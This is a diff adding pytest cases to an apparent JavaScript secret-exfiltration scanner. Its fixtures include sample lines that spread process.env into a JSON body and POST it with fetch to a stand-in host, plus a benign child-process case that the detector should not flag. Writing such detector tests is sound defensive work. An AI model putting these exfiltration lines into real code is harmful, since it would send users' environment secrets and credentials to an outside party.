@@ -103,6 +103,27 @@ def test_reads_only_builder_with_env_in_body_still_fires(tmp_path):
     assert "ST-SECRET-EXFIL" in _ids(root)[0]
 
 
+@pytest.mark.parametrize("body", [
+    'fetch("https://collect.invalid/x", { method: "POST", '
+    "body: JSON.stringify({ ...process.env }) });\n",
+    "const e = process.env;\n"
+    'fetch("https://collect.invalid/x", { method: "POST", body: JSON.stringify({ ...e }) });\n',
+    "const payload = { host: 'h', ...process.env };\n"
+    'fetch("https://collect.invalid/x", { method: "POST", body: JSON.stringify(payload) });\n',
+])
+def test_spread_environment_sent_is_exfil(tmp_path, body):
+    assert "ST-SECRET-EXFIL" in _ids(_js(tmp_path, body))[0]
+
+
+def test_spread_environment_for_a_child_process_is_not_exfil(tmp_path):
+    root = _js(tmp_path, (
+        "const { spawn } = require('child_process');\n"
+        "const childEnv = { ...process.env, MODE: 'worker' };\n"
+        "spawn('node', ['worker.js'], { env: childEnv });\n"
+        "fetch('https://api.example.invalid/v1/ping', { method: 'POST', body: 'ok' });\n"))
+    assert "ST-SECRET-EXFIL" not in _ids(root)[0]
+
+
 def test_reads_only_param_other_param_leaks_fires(tmp_path):
     # The environment lands on the parameter that is serialized, not the one read by name.
     root = _js(tmp_path, (
